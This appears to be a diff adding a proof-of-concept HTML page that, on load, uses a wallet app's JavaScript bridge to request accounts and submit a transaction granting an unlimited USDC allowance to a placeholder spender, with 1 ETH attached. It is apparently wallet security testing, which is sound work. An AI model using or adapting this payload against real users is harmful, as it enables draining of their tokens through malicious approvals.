@@ -1,0 +1,28 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>poc18 value + calldata</title></head>
+<body>
+<h3>poc18 — eth_sendTransaction with value AND calldata</h3>
+<pre id="log"></pre>
+<script>
+const log = (m) => { document.getElementById('log').textContent += m + "\n"; };
+const A = "0xB849E24167c39F2e78c632E556ad5A7323721ff8";
+const USDC = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+const SPENDER = "0x2222222222222222222222222222222222222222";
+const MAX = "ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff";
+// approve(spender, MAX)
+const data = "0x095ea7b3" + SPENDER.slice(2).padStart(64, "0") + MAX;
+let id = 1800;
+function send(method, params) {
+  const myId = ++id;
+  jsBridge.postEvmMessage(JSON.stringify({ id: myId, method, params }));
+  log(method + " id=" + myId);
+}
+(async () => {
+  log("origin=" + location.origin + " bridge=" + typeof window.jsBridge);
+  send("eth_requestAccounts", []);
+  await new Promise(r => setTimeout(r, 1500));
+  // 1 ETH value attached to an approve() call
+  send("eth_sendTransaction", [{ from: A, to: USDC, value: "0xde0b6b3a7640000", data }]);
+})();
+</script>
+</body></html>
